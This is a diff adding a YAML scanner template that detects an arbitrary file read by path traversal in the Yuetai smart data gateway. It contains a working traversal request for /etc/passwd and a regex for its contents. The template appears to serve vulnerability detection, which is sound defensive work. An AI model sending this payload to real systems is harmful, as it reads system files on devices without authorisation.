@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-yuetai-resources-fileread
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/FWlib3/resources//../../../../../../../../etc/passwd"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "静态资源路径未做归一化，穿越读取 /etc/passwd"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: |-
+      root:[^:\r\n]*:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 悦泰节能智能数据网关
+Lang:
+  - php
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 悦泰节能智能数据网关 resources 任意文件读取漏洞
+    Description: |
+      悦泰节能智能数据网关对 /FWlib3/resources/ 下的静态资源路径未做规范化，多余 ../ 可穿越读取系统任意文件。
+      判定依据：读取 /etc/passwd 时响应包含 root:x:0:0 格式记录。
+      已知边界：Web 服务器自行归一化路径时不命中。
+    Solution: |
+      对资源路径做规范化与白名单校验。
+  en:
+    Name: Yuetai Gateway resources Arbitrary File Read
+    Description: |
+      Static resource paths under /FWlib3/resources/ are not normalized, allowing traversal to /etc/passwd. Detection: response contains a passwd record like root:x:0:0.
+      Known limits: web servers that normalize paths prevent the traversal.
+    Solution: |
+      Normalize and whitelist resource paths.
